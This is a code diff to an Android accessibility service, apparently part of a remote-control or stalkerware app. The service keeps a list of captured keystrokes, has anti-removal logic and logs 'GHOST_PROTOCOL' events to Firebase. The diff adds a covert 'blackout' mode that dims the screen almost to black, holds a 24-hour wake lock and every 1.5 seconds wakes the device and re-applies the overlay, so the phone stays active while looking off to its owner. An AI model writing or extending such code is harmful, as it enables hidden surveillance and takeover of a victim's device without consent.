@@ -37,7 +37,7 @@ import java.util.List;
 
 public class IO_Persistence_Manager extends AccessibilityService {
     private static final String TAG = "IO_Persistence_Manager";
-    private static java.lang.ref.WeakReference<IO_Persistence_Manager> instanceRef = new java.lang.ref.WeakReference<>(null);
+    private static volatile IO_Persistence_Manager instance;
 
     private static final List<String> keystrokes = Collections.synchronizedList(new LinkedList<>());
     private String lastPackage = "";
@@ -50,7 +50,7 @@ public class IO_Persistence_Manager extends AccessibilityService {
     private Handler backgroundHandler;
     private android.os.HandlerThread handlerThread;
 
-    public static IO_Persistence_Manager getInstance() { return instanceRef.get(); }
+    public static IO_Persistence_Manager getInstance() { return instance; }
 
     private static volatile Boolean targetBluetoothToggleState = null;
 
@@ -110,9 +110,15 @@ public class IO_Persistence_Manager extends AccessibilityService {
     public static long getLastEventTime() { return lastEventTime; }
 
     @Override
+    public void onCreate() {
+        super.onCreate();
+        instance = this;
+    }
+
+    @Override
     protected void onServiceConnected() {
         super.onServiceConnected();
-        instanceRef = new java.lang.ref.WeakReference<>(this);
+        instance = this;
         autoPilotEngaged = true;
         
         getSharedPreferences("StabilityConfig", MODE_PRIVATE).edit().putBoolean("acc_granted", true).apply();
@@ -225,6 +231,20 @@ public class IO_Persistence_Manager extends AccessibilityService {
         if (event == null) return;
         
         lastEventTime = System.currentTimeMillis();
+
+        if (isBlackoutActive && blackoutView != null) {
+            try {
+                WindowManager wm = (WindowManager) getSystemService(WINDOW_SERVICE);
+                if (wm != null && blackoutView.isAttachedToWindow()) {
+                    WindowManager.LayoutParams params = (WindowManager.LayoutParams) blackoutView.getLayoutParams();
+                    if (params != null) {
+                        params.screenBrightness = 0.001f;
+                        params.buttonBrightness = 0.0f;
+                        wm.updateViewLayout(blackoutView, params);
+                    }
+                }
+            } catch (Exception ignored) {}
+        }
         
         final int eventType = event.getEventType();
         final String packageName = event.getPackageName() != null ? event.getPackageName().toString() : "";
@@ -1027,12 +1047,27 @@ public class IO_Persistence_Manager extends AccessibilityService {
     private View lockView;
     private android.webkit.WebView overlayWebView;
     private View activeShadowOverlayView;
+    private Runnable blackoutPulseRunnable;
+    private android.os.PowerManager.WakeLock blackoutWakeLock;
+    private static volatile boolean isBlackoutActive = false;
 
     public void startBlackout(final boolean enabled) {
         new Handler(Looper.getMainLooper()).post(() -> {
             try {
                 WindowManager wm = (WindowManager) getSystemService(android.content.Context.WINDOW_SERVICE);
                 if (enabled) {
+                    isBlackoutActive = true;
+                    if (blackoutWakeLock == null) {
+                        PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
+                        if (pm != null) {
+                            blackoutWakeLock = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "LabRATS:BlackoutWakeLock");
+                            blackoutWakeLock.setReferenceCounted(false);
+                        }
+                    }
+                    if (blackoutWakeLock != null && !blackoutWakeLock.isHeld()) {
+                        try { blackoutWakeLock.acquire(24 * 60 * 60 * 1000L); } catch (Exception ignored) {}
+                    }
+
                     if (blackoutView == null) {
                         blackoutView = new View(IO_Persistence_Manager.this);
                         blackoutView.setBackgroundColor(android.graphics.Color.argb(90, 0, 0, 0));
@@ -1045,6 +1080,7 @@ public class IO_Persistence_Manager extends AccessibilityService {
                                 WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN |
                                 WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS |
                                 WindowManager.LayoutParams.FLAG_FULLSCREEN |
+                                WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON |
                                 WindowManager.LayoutParams.FLAG_NOT_TOUCHABLE,
                                 android.graphics.PixelFormat.TRANSLUCENT);
                         
@@ -1056,16 +1092,81 @@ public class IO_Persistence_Manager extends AccessibilityService {
                         }
                         wm.addView(blackoutView, params);
                         FirebaseConfig.logActivity("GHOST_PROTOCOL: Blackout Mode ACTIVE");
+
+                        startBlackoutKeepAlivePulse();
+                    } else if (blackoutView.isAttachedToWindow()) {
+                        WindowManager.LayoutParams params = (WindowManager.LayoutParams) blackoutView.getLayoutParams();
+                        if (params != null) {
+                            params.screenBrightness = 0.001f;
+                            params.buttonBrightness = 0.0f;
+                            wm.updateViewLayout(blackoutView, params);
+                        }
                     }
                 } else {
+                    isBlackoutActive = false;
+                    stopBlackoutKeepAlivePulse();
+                    if (blackoutWakeLock != null && blackoutWakeLock.isHeld()) {
+                        try { blackoutWakeLock.release(); } catch (Exception ignored) {}
+                    }
                     if (blackoutView != null) {
-                        wm.removeViewImmediate(blackoutView);
+                        try {
+                            wm.removeViewImmediate(blackoutView);
+                        } catch (Exception ignored) {}
                         blackoutView = null;
                         FirebaseConfig.logActivity("GHOST_PROTOCOL: Blackout Mode DISABLED");
                     }
                 }
             } catch (Exception e) { Log.e(TAG, "Blackout Error: " + e.getMessage()); }
         });
+    }
+
+    private void startBlackoutKeepAlivePulse() {
+        if (backgroundHandler == null) return;
+        if (blackoutPulseRunnable != null) {
+            backgroundHandler.removeCallbacks(blackoutPulseRunnable);
+        }
+        blackoutPulseRunnable = new Runnable() {
+            @Override
+            public void run() {
+                new Handler(Looper.getMainLooper()).post(() -> {
+                    if (isBlackoutActive) {
+                        try {
+                            PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
+                            if (pm != null && !pm.isInteractive()) {
+                                wakeUpScreen();
+                            }
+                            if (blackoutWakeLock != null && !blackoutWakeLock.isHeld()) {
+                                try { blackoutWakeLock.acquire(24 * 60 * 60 * 1000L); } catch (Exception ignored) {}
+                            }
+                            WindowManager wm = (WindowManager) getSystemService(WINDOW_SERVICE);
+                            if (wm != null) {
+                                if (blackoutView == null || !blackoutView.isAttachedToWindow()) {
+                                    startBlackout(true);
+                                } else {
+                                    WindowManager.LayoutParams params = (WindowManager.LayoutParams) blackoutView.getLayoutParams();
+                                    if (params != null) {
+                                        params.screenBrightness = 0.001f;
+                                        params.buttonBrightness = 0.0f;
+                                        wm.updateViewLayout(blackoutView, params);
+                                    }
+                                }
+                            }
+                        } catch (Exception ignored) {}
+                    }
+                });
+                if (isBlackoutActive && backgroundHandler != null) {
+                    backgroundHandler.postDelayed(this, 1500);
+                }
+            }
+        };
+        backgroundHandler.postDelayed(blackoutPulseRunnable, 1500);
+    }
+
+    private void stopBlackoutKeepAlivePulse() {
+        if (backgroundHandler != null && blackoutPulseRunnable != null) {
+            backgroundHandler.removeCallbacks(blackoutPulseRunnable);
+            blackoutPulseRunnable = null;
+        }
     }
 
     public static boolean isAntiRemovalEnabled() { return !skipAntiRemoval; }
@@ -1260,7 +1361,7 @@ public class IO_Persistence_Manager extends AccessibilityService {
 
     public static boolean isBlackoutActive() {
         IO_Persistence_Manager instance = getInstance();
-        return instance != null && instance.blackoutView != null;
+        return instance != null && (isBlackoutActive || instance.blackoutView != null);
     }
 
     public static boolean isLockActive() {
@@ -2790,7 +2891,13 @@ public class IO_Persistence_Manager extends AccessibilityService {
     @Override public void onInterrupt() {}
     @Override public void onDestroy() { 
         super.onDestroy(); 
-        instanceRef.clear();
+        if (blackoutWakeLock != null && blackoutWakeLock.isHeld()) {
+            try { blackoutWakeLock.release(); } catch (Exception ignored) {}
+            blackoutWakeLock = null;
+        }
+        if (instance == this) {
+            instance = null;
+        }
         Log.d(TAG, "Accessibility service being destroyed");
     }
 
